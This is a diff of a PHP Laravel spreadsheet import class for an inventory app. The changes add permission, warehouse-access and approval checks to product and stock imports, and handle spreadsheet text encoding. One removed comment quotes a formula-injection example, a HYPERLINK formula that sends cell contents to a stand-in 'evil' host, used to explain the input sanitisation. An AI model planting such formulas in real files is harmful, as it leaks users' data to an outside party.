@@ -4,27 +4,37 @@ declare(strict_types=1);
 
 namespace App\Imports;
 
+use App\Enums\Permission;
 use App\Models\Inventory\Product;
 use App\Models\Inventory\ProductCategory;
 use App\Models\Inventory\ProductLocation;
 use App\Models\Inventory\StockAdjustment;
 use App\Models\Inventory\Supplier;
 use App\Models\User;
+use App\Services\ApprovalService;
 use App\Services\ProductLocationStockService;
 use App\Services\ProductService;
+use App\Services\WarehouseAccessService;
 use App\Support\ProductCurrencyColumns;
+use App\Support\ProductSpreadsheetText;
+use App\Support\ProductSpreadsheetValueBinder;
 use App\Support\SpreadsheetSafety;
+use Illuminate\Auth\Access\AuthorizationException;
 use Illuminate\Database\QueryException;
 use Illuminate\Support\Arr;
 use Illuminate\Support\Collection;
 use Illuminate\Support\Facades\DB;
 use Illuminate\Support\Facades\Log;
 use Illuminate\Support\Facades\Validator;
+use InvalidArgumentException;
 use Maatwebsite\Excel\Concerns\SkipsFailures;
 use Maatwebsite\Excel\Concerns\SkipsOnFailure;
 use Maatwebsite\Excel\Concerns\ToCollection;
 use Maatwebsite\Excel\Concerns\WithChunkReading;
+use Maatwebsite\Excel\Concerns\WithCustomValueBinder;
+use Maatwebsite\Excel\Concerns\WithEvents;
 use Maatwebsite\Excel\Concerns\WithHeadingRow;
+use Maatwebsite\Excel\Events\BeforeImport;
 
 /**
  * Import class for processing product data from Excel files.
@@ -32,7 +42,7 @@ use Maatwebsite\Excel\Concerns\WithHeadingRow;
  * Handles importing and updating products from spreadsheet data,
  * including automatic creation of categories and locations.
  */
-final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkReading, WithHeadingRow
+final class ProductsImport extends ProductSpreadsheetValueBinder implements SkipsOnFailure, ToCollection, WithChunkReading, WithCustomValueBinder, WithEvents, WithHeadingRow
 {
     use SkipsFailures;
 
@@ -85,6 +95,14 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
     protected int $rowOffset = 0;
 
     /**
+     * The importer's accessible warehouse ids, memoized (false = not yet
+     * looked up, null = unrestricted).
+     *
+     * @var array<int, int>|false|null
+     */
+    private array|false|null $accessibleWarehouseIds = false;
+
+    /**
      * Whether unknown price_xxx columns have already been reported, so the
      * warning is raised once per file rather than once per row.
      */
@@ -113,43 +131,92 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
      * product row lock, with the location bins moved in step. A sheet
      * exported before a sale and re-imported after it therefore shows up as
      * an audited recount rather than silently overwriting the count.
+     *
+     * A stock change needs manage_stock, is skipped when the organization's
+     * approval rules would hold the same adjustment, and a restricted
+     * importer draws down only their own warehouses' bins and books units
+     * up only into one of their locations. A skipped stock change leaves the
+     * row's other columns imported and adds a row warning saying why.
      */
-    private function bookImportedStock(Product $product, int $target): void
+    private function bookImportedStock(Product $product, int $target, int $rowNumber): void
     {
-        DB::transaction(function () use ($product, $target) {
-            $locked = Product::withoutGlobalScopes()->whereKey($product->id)->lockForUpdate()->firstOrFail();
-            $delta = $target - (int) $locked->stock;
+        try {
+            // Its own savepoint: a refused movement rolls back only the
+            // stock change, never the row's other columns.
+            $skipped = DB::transaction(fn (): ?string => $this->moveImportedStock($product, $target));
+        } catch (AuthorizationException) {
+            $skipped = 'this product\'s stock is not in your accessible warehouses, so the import cannot change it';
+        }
 
-            if ($delta === 0) {
-                return;
-            }
+        if ($skipped !== null) {
+            $this->warn($rowNumber, "Stock not changed: {$skipped}. The other columns were imported.");
+        }
+    }
 
-            $bins = app(ProductLocationStockService::class);
+    /**
+     * @return string|null why the stock change was skipped, or null when it was booked (or there was none)
+     *
+     * @throws AuthorizationException when a restricted importer's warehouses cannot take the movement
+     */
+    private function moveImportedStock(Product $product, int $target): ?string
+    {
+        $locked = Product::withoutGlobalScopes()->whereKey($product->id)->lockForUpdate()->firstOrFail();
+        $delta = $target - (int) $locked->stock;
 
-            // Draw bins down before the total falls (the lazy seed reads the
-            // pre-change stock); book them up after it rises.
-            if ($delta < 0) {
-                $bins->consume($locked, -$delta);
-            }
+        if ($delta === 0) {
+            return null;
+        }
 
-            StockAdjustment::adjust(
-                $locked,
-                $delta,
-                'recount',
-                'Product import',
-                "Stock set to {$target} by import",
-                actor: $this->actor,
-                // The bins move just above and below.
-                syncBins: false,
-            );
+        $actor = $this->actingUser();
+        if ($actor !== null && ! $actor->hasPermission(Permission::MANAGE_STOCK)) {
+            return 'changing stock needs the manage_stock permission';
+        }
 
-            if ($delta > 0) {
-                $bins->receive($locked, $delta);
-            }
+        if (app(ApprovalService::class)->stockAdjustmentNeedsApproval($locked, null, $delta)) {
+            return "a change of {$delta} needs approval under this organization's stock adjustment rules; submit a stock adjustment instead";
+        }
 
-            $product->setRawAttributes(array_merge($product->getAttributes(), ['stock' => $target]));
-            $product->syncOriginal();
-        });
+        $bins = app(ProductLocationStockService::class);
+
+        // Draw bins down before the total falls (the lazy seed reads the
+        // pre-change stock); book them up after it rises.
+        if ($delta < 0) {
+            $bins->consume($locked, -$delta, actor: $actor);
+        } elseif ($actor !== null) {
+            $this->authorizeLocation($actor, $locked->location_id === null ? null : (int) $locked->location_id);
+        }
+
+        StockAdjustment::adjust(
+            $locked,
+            $delta,
+            'recount',
+            'Product import',
+            "Stock set to {$target} by import",
+            actor: $this->actor,
+            // The bins move just above and below.
+            syncBins: false,
+        );
+
+        if ($delta > 0) {
+            $bins->receive($locked, $delta);
+        }
+
+        $product->setRawAttributes(array_merge($product->getAttributes(), ['stock' => $target]));
+        $product->syncOriginal();
+
+        return null;
+    }
+
+    public function registerEvents(): array
+    {
+        return [BeforeImport::class => [$this, 'configureTextReader']];
+    }
+
+    public function configureTextReader(BeforeImport $event): void
+    {
+        // XLSX readers set values explicitly; their workbook binder must be
+        // configured before loading, including when the file is chunked.
+        $event->reader->getPhpSpreadsheetReader()->setValueBinder($this);
     }
 
     public function collection(Collection $rows): void
@@ -160,13 +227,26 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
             $rowNumber = $this->rowOffset + $index + 2;
 
             try {
+                $row = clone $row;
+                ProductSpreadsheetText::decodeRow($row);
+
                 // Validate the row
                 $currencyColumns = $this->currencyColumns($row->keys()->all(), $rowNumber);
+
+                // Spreadsheet rows do not pass through HTTP's empty-string
+                // normalization. Blank optional costs are null, not SQL strings.
+                foreach (['purchase_price', 'tax_rate'] as $optional) {
+                    if (is_string($row->get($optional)) && trim($row->get($optional)) === '') {
+                        $row->put($optional, null);
+                    }
+                }
 
                 $rules = [
                     'name' => 'required|string|max:255',
                     'sku' => 'required|string|max:255',
                     'price' => 'required|numeric|min:0',
+                    'purchase_price' => 'nullable|numeric|min:0',
+                    'tax_rate' => 'nullable|numeric|decimal:0,3|min:0|max:100',
                     'stock' => 'required|integer|min:0',
                     'min_stock' => 'nullable|integer|min:0',
                 ];
@@ -189,6 +269,13 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
                 // and warn, rather than silently letting a later row overwrite
                 // the product created earlier in the same file.
                 $sku = (string) $row['sku'];
+                if (! ProductSpreadsheetText::isEncoded($row) && str_starts_with($sku, "'")
+                    && SpreadsheetSafety::neutralise(substr($sku, 1)) === $sku
+                    && ! Product::withTrashed()->where('organization_id', $this->organizationId)->where('sku', $sku)->exists()
+                    && Product::withTrashed()->where('organization_id', $this->organizationId)->where('sku', substr($sku, 1))->exists()) {
+                    throw new InvalidArgumentException('This SKU is ambiguous with an escaped value from an older export. Export the products again and retain the Inventoros Text Encoding column.');
+                }
+
                 if (isset($this->seenSkus[$sku])) {
                     $this->warnings[] = [
                         'row' => $rowNumber,
@@ -228,12 +315,80 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
     }
 
     /**
+     * The importing user: the one given, else the signed-in user. Null only
+     * for a system caller, which is not narrowed.
+     */
+    private function actingUser(): ?User
+    {
+        $user = $this->actor ?? auth()->user();
+
+        return $user instanceof User ? $user : null;
+    }
+
+    /**
+     * @throws AuthorizationException
+     */
+    private function requirePermission(User $user, Permission $permission, string $message): void
+    {
+        if (! $user->hasPermission($permission)) {
+            throw new AuthorizationException($message);
+        }
+    }
+
+    /**
+     * The importer's accessible warehouse ids (null when unrestricted),
+     * looked up once per import rather than once per row.
+     *
+     * @return array<int, int>|null
+     */
+    private function accessibleWarehouseIds(User $user): ?array
+    {
+        if ($this->accessibleWarehouseIds === false) {
+            $this->accessibleWarehouseIds = app(WarehouseAccessService::class)->accessibleWarehouseIds($user);
+        }
+
+        return $this->accessibleWarehouseIds;
+    }
+
+    private function isRestricted(User $user): bool
+    {
+        return $this->accessibleWarehouseIds($user) !== null;
+    }
+
+    /**
+     * The WarehouseAccessService::authorizeLocation() rule, against the
+     * memoized warehouse ids.
+     *
+     * @throws AuthorizationException
+     */
+    private function authorizeLocation(User $user, ?int $locationId): void
+    {
+        $ids = $this->accessibleWarehouseIds($user);
+        if ($ids === null) {
+            return;
+        }
+
+        $warehouseId = $locationId === null ? null : ProductLocation::withoutGlobalScopes()->whereKey($locationId)->value('warehouse_id');
+
+        if ($warehouseId === null || ! in_array((int) $warehouseId, $ids, true)) {
+            throw new AuthorizationException('You do not have access to this location\'s warehouse.');
+        }
+    }
+
+    /**
      * Create or update one validated row's product (with its category,
      * location and supplier link).
+     *
+     * The importer needs create_products to create and edit_products to
+     * update or restore a product, and a warehouse-restricted importer may
+     * only touch locations in their own warehouses. A refusal throws, which
+     * rolls the row back and reports it as a row error.
      *
      * @param  Collection<string, mixed>  $row
      * @param  array<string, string>  $currencyColumns
      * @return bool true when a product was created, false when one was updated
+     *
+     * @throws AuthorizationException
      */
     private function saveRow(Collection $row, int $rowNumber, array $currencyColumns): bool
     {
@@ -264,6 +419,13 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
                 ]
             );
             $locationId = $location->id;
+
+            // A location the import creates belongs to no warehouse, which a
+            // restricted importer cannot use (rolled back with the row).
+            $actor = $this->actingUser();
+            if ($location->wasRecentlyCreated && $actor !== null && $this->isRestricted($actor)) {
+                throw new AuthorizationException("Location '{$row['location']}' does not exist. Locations created by an import belong to no warehouse, so you cannot use them; ask an administrator to create it in one of your warehouses first.");
+            }
         }
 
         // Check if product exists (by SKU) — include soft-deleted rows:
@@ -275,16 +437,53 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
             ->where('organization_id', $this->organizationId)
             ->first();
 
-        // Convert status string to is_active boolean
-        $status = $row['status'] ?? 'active';
-        $isActive = strtolower($status) === 'active';
+        // Updating from a file that leaves a column out keeps that field: a
+        // sku,name,price,stock sheet must not blank every product's
+        // category, location, barcode, notes and status. A column that is
+        // present with an empty cell still clears the field.
+        if ($product) {
+            if (! $row->has('category')) {
+                $categoryId = $product->category_id;
+            }
+            if (! $row->has('location')) {
+                $locationId = $product->location_id === null ? null : (int) $product->location_id;
+            }
+        }
 
-        // Strip leading formula triggers from imported strings so
-        // a tenant-uploaded row that says
-        //   name = =HYPERLINK("https://evil/?leak="&A2,"safe")
-        // doesn't land in the DB and re-export to a downloader
-        // whose spreadsheet viewer evaluates it.
-        $sanitise = fn ($v) => SpreadsheetSafety::sanitiseImport($v);
+        $actor = $this->actingUser();
+        if ($actor !== null) {
+            if ($product) {
+                $this->requirePermission($actor, Permission::EDIT_PRODUCTS, 'Updating an existing product needs the edit_products permission; the row was skipped.');
+
+                // Moving the product's primary location needs access to both.
+                $currentLocationId = $product->location_id === null ? null : (int) $product->location_id;
+                if ($locationId === null && $currentLocationId !== null && $this->isRestricted($actor)) {
+                    throw new AuthorizationException('The location column is blank, which would remove this product\'s location. You can only keep products in your assigned warehouses, so fill in its location.');
+                }
+                if ($currentLocationId !== $locationId) {
+                    if ($currentLocationId !== null) {
+                        $this->authorizeLocation($actor, $currentLocationId);
+                    }
+                    $this->authorizeLocation($actor, $locationId);
+                }
+            } else {
+                $this->requirePermission($actor, Permission::CREATE_PRODUCTS, 'Creating a product needs the create_products permission; the row was skipped.');
+
+                // Opening stock with no location belongs to no warehouse.
+                if ($locationId !== null || (int) $row['stock'] > 0) {
+                    $this->authorizeLocation($actor, $locationId);
+                }
+            }
+        }
+
+        // Convert status string to is_active boolean ("Active " counts).
+        $status = $row['status'] ?? 'active';
+        $isActive = strtolower(trim((string) $status)) === 'active';
+
+        // Marked exports have already been decoded without losing literal
+        // identifiers. Every subsequent export still escapes formula cells.
+        // Unmarked third-party files retain their existing input sanitization.
+        $sanitise = fn ($value) => ProductSpreadsheetText::isEncoded($row) ? $value : SpreadsheetSafety::sanitiseImport($value);
 
         $productData = [
             'name' => $sanitise($row['name']),
@@ -305,6 +504,28 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
             'organization_id' => $this->organizationId,
         ];
 
+        if ($product) {
+            $optionalColumns = [
+                'barcode' => 'barcode',
+                'description' => 'description',
+                'purchase_price' => 'purchase_price',
+                'min_stock' => 'min_stock',
+                'status' => 'is_active',
+                'notes' => 'notes',
+            ];
+            foreach ($optionalColumns as $column => $field) {
+                if (! $row->has($column)) {
+                    unset($productData[$field]);
+                }
+            }
+        }
+
+        // A file without a tax_rate column leaves the rate alone (files made
+        // before the column existed); a blank cell clears it.
+        if ($row->has('tax_rate')) {
+            $productData['tax_rate'] = $row['tax_rate'];
+        }
+
         if ($currencyColumns !== []) {
             $productData['price_in_currencies'] = $this->mergeCurrencyPrices(
                 $product?->price_in_currencies,
@@ -322,12 +543,14 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
             // The sheet's stock is booked as a ledgered recount
             // (locked, audited, binned), never written to the row.
             $product->update(Arr::except($productData, ['stock']));
-            $this->bookImportedStock($product, (int) $row['stock']);
+            $this->bookImportedStock($product, (int) $row['stock'], $rowNumber);
             $created = false;
         } else {
             // Create new product; its stock is an opening ledger row.
             $product = Product::create($productData);
-            app(ProductService::class)->recordOpeningStock($product, $this->actor);
+            // The row's location was authorized above against the warehouse
+            // ids memoized for this import, so don't look them up again.
+            app(ProductService::class)->recordOpeningStock($product, $this->actor, locationAuthorized: $this->actingUser() !== null);
             $created = true;
         }
 
@@ -338,17 +561,21 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
 
     /**
      * Link the row's primary supplier (supplier_code, else supplier_name) with
-     * its supplier_sku and supplier_cost. An unknown supplier or a bad cost is
-     * a row warning, never a failed row: the product itself is already saved.
+     * its supplier_sku and supplier_cost (in supplier_cost_currency; blank
+     * keeps the link's currency, the supplier's for a new link). An unknown
+     * supplier, a bad cost or a bad currency is a row warning, never a failed
+     * row: the product itself is already saved.
      *
      * @param  Collection<string, mixed>|array<string, mixed>  $row
      */
     protected function applyPrimarySupplier(Product $product, $row, int $rowNumber): void
     {
-        $code = trim((string) ($row['supplier_code'] ?? ''));
-        $name = trim((string) ($row['supplier_name'] ?? ''));
-        $sku = trim((string) ($row['supplier_sku'] ?? ''));
+        $text = fn ($value) => ProductSpreadsheetText::isEncoded($row) ? (string) $value : trim((string) $value);
+        $code = $text($row['supplier_code'] ?? '');
+        $name = $text($row['supplier_name'] ?? '');
+        $sku = $text($row['supplier_sku'] ?? '');
         $cost = trim((string) ($row['supplier_cost'] ?? ''));
+        $costCurrency = strtoupper(trim((string) ($row['supplier_cost_currency'] ?? '')));
 
         if ($code === '' && $name === '') {
             if ($sku !== '' || $cost !== '') {
@@ -386,9 +613,15 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
             }
         }
 
+        if ($costCurrency !== '' && preg_match('/^[A-Z]{3}$/', $costCurrency) !== 1) {
+            $this->warn($rowNumber, "Invalid supplier_cost_currency '{$costCurrency}' ignored.");
+            $costCurrency = '';
+        }
+
         app(ProductService::class)->setPrimarySupplier($product, $supplier->id, [
-            'supplier_sku' => $sku !== '' ? mb_substr((string) SpreadsheetSafety::sanitiseImport($sku), 0, 255) : null,
+            'supplier_sku' => $sku !== '' ? mb_substr((string) (ProductSpreadsheetText::isEncoded($row) ? $sku : SpreadsheetSafety::sanitiseImport($sku)), 0, 255) : null,
             'cost_price' => $costPrice,
+            'cost_currency' => $costCurrency !== '' ? $costCurrency : null,
         ]);
     }
 
@@ -497,7 +730,7 @@ final class ProductsImport implements SkipsOnFailure, ToCollection, WithChunkRea
      */
     protected function uniqueLocationCode(string $name): string
     {
-        $base = strtoupper(substr($name, 0, 3));
+        $base = mb_strtoupper(mb_substr($name, 0, 3));
         if ($base === '') {
             $base = 'LOC';
         }
